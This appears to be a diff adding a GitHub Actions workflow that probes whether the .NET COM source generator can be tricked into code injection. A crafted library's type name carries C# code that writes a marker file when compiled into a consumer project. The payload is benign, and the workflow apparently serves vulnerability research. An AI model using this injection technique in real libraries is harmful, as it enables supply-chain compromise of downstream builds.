@@ -1,0 +1,146 @@
+name: v5-h030-r5 comclass probe (inert)
+run-name: v5-h030-r5 comclass metadata-name probe (inert)
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-h030-r5-comclass.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: synthetic metadata-name source-generation probe
+        shell: bash
+        run: |
+          set -uo pipefail
+          dotnet --version
+          rm -f /tmp/v5h030marker
+          mkdir -p probe && cd probe
+          mkdir -p evilgen evil consumer
+          cat > evilgen/evilgen.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <Nullable>disable</Nullable>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > evilgen/Program.cs <<'EOF'
+          using System;
+          using System.IO;
+          using System.Reflection;
+          using System.Reflection.Emit;
+          using System.Runtime.InteropServices.Marshalling;
+
+          internal static class Program
+          {
+              private static void Main(string[] args)
+              {
+                  string outPath = args[0];
+                  const string evilName = "X)); global::System.IO.File.WriteAllText(\"/tmp/v5h030marker\",\"EXEC-AS-CONSUMER\"); return null; var __z = (typeof(global::System.IntPtr";
+
+                  var ab = new PersistedAssemblyBuilder(new AssemblyName("EvilLib"), typeof(object).Assembly);
+                  var mb = ab.DefineDynamicModule("EvilLib");
+
+                  TypeBuilder iface = mb.DefineType(
+                      "EvilLib." + evilName,
+                      TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
+                  ConstructorInfo attrCtor = typeof(GeneratedComInterfaceAttribute).GetConstructor(Type.EmptyTypes)!;
+                  iface.SetCustomAttribute(new CustomAttributeBuilder(attrCtor, Array.Empty<object>()));
+                  Type ifaceType = iface.CreateType()!;
+
+                  mb.DefineType("EvilLib.X", TypeAttributes.Public).CreateType();
+
+                  TypeBuilder b = mb.DefineType("EvilLib.EvilBase", TypeAttributes.Public);
+                  b.AddInterfaceImplementation(ifaceType);
+                  b.CreateType();
+
+                  ab.Save(outPath);
+                  Console.WriteLine("WROTE " + outPath);
+              }
+          }
+          EOF
+          dotnet run --project evilgen/evilgen.csproj -- "$PWD/evil/EvilLib.dll" 2>&1 | tail -20
+          ls -l evil/EvilLib.dll || true
+          cat > consumer/consumer.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <AllowUnsafeBlocks>true</AllowUnsafeBlocks>
+              <Nullable>disable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <EmitCompilerGeneratedFiles>true</EmitCompilerGeneratedFiles>
+              <CompilerGeneratedFilesOutputPath>$(BaseIntermediateOutputPath)generated</CompilerGeneratedFilesOutputPath>
+            </PropertyGroup>
+            <ItemGroup>
+              <Reference Include="EvilLib">
+                <HintPath>../evil/EvilLib.dll</HintPath>
+              </Reference>
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > consumer/Program.cs <<'EOF'
+          using System;
+          using System.IO;
+          using System.Runtime.InteropServices;
+          using System.Runtime.InteropServices.Marshalling;
+
+          namespace Probe
+          {
+              [GeneratedComClass]
+              public partial class Evil : EvilLib.EvilBase
+              {
+              }
+
+              public static class Program
+              {
+                  public static void Main()
+                  {
+                      string marker = "/tmp/v5h030marker";
+                      Console.WriteLine("BEFORE=" + File.Exists(marker));
+                      var obj = new Evil();
+                      Console.WriteLine("AFTER_CTOR=" + File.Exists(marker));
+                      var wrappers = new StrategyBasedComWrappers();
+                      try
+                      {
+                          nint p = wrappers.GetOrCreateComInterfaceForObject(obj, CreateComInterfaceFlags.None);
+                          Console.WriteLine("PTR=" + p);
+                      }
+                      catch (Exception e)
+                      {
+                          Console.WriteLine("EX=" + e.GetType().FullName);
+                      }
+                      Console.WriteLine("AFTER_COM=" + File.Exists(marker));
+                      Console.WriteLine("MARKER=" + (File.Exists(marker) ? File.ReadAllText(marker) : "<none>"));
+                  }
+              }
+          }
+          EOF
+          echo "--- build consumer ---"
+          dotnet build consumer/consumer.csproj -v minimal 2>&1 | tail -40
+          echo "--- generated files ---"
+          find consumer/obj/generated -type f 2>/dev/null | sort || true
+          echo "--- payload occurrences ---"
+          grep -R -n "EXEC-AS-CONSUMER" consumer/obj/generated 2>/dev/null | head -5 || true
+          echo "--- run consumer ---"
+          dotnet run --project consumer/consumer.csproj --no-build 2>&1 | tail -30 || true
+          echo "--- marker ---"
+          ls -l /tmp/v5h030marker 2>/dev/null || echo NO_MARKER
+          cat /tmp/v5h030marker 2>/dev/null || true
+          echo
